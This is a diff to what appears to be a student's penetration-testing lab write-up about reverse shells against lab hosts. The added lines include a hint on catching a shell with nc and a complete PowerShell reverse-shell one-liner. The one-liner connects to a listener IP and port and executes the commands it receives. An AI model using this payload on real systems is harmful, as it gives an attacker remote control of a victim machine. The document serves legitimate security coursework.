@@ -41,6 +41,7 @@ ls /
 <img width="655" alt="Deliverable 1" src="https://user-images.githubusercontent.com/60114072/200021099-8a4233da-147e-4187-9b35-3f08287c09e5.png">
 
 ### Deliverable 2.  Try this out on Pippen by leveraging an uploaded webshell or reverse shell on pippen to run a similar command to connect back to a listener.  You may need to upload a small shell script to make this happen, particularly if you are using the simple-backdoor.php script.  Provide a screenshot similar to the one below that shows you invoking the reverse shell on the target via curl or your web browser and catching the connection on your kali box.
+* Hints:  Remember on this, you will need to target your wg0 interface as pippen is on the target network.  Provide a screenshot showing the command launched through your shell and the caught nc connection.
 * run ```ip a``` to find your inet address
 <img width="573" alt="Deliverable 2a" src="https://user-images.githubusercontent.com/60114072/200026397-7761897b-5d12-4323-8bef-2b3846b97265.png">
 
@@ -75,16 +76,15 @@ hostname
 <img width="1200" alt="Deliverable 2" src="https://user-images.githubusercontent.com/60114072/200203323-0fe51078-8c7f-43b1-ae00-507a337e8a2a.png">
 
 
+## Windows Powershell Reverse Shell
+### References
+* https://book.hacktricks.xyz/shells/shells/windows
 
-
-
-
-
-
-
-
-
-
+* The following powershell code is run via cmd.exe. Changed ATTACKERIP and ATTACKERPORT to the eth0 IP on kali and port you assigned to a nc listener.
+* Open command prompt and run the following script
+```
+powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.106',4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+```
 
 
 
